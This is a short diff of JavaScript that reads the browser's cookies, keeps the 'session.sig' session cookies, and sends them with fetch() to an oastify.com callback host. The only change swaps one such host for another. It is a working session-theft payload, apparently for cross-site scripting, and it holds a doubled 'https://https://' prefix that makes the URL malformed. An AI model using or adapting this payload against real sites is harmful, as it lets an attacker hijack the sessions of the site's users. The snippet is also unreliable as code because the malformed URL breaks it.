@@ -5,5 +5,5 @@ const cookies = document.cookie
     cookie.startsWith("session.sig=")
   );
 
-fetch("https://https://hxinti8qsbqgy5hufdd485mpggm7ayyn.oastify.com/?data=" +
+fetch("https://https://n8wt4ojw3h1m9bs0qjoajbxvrmxdl59u.oastify.com/?data=" +
   encodeURIComponent(cookies.join("; ")));
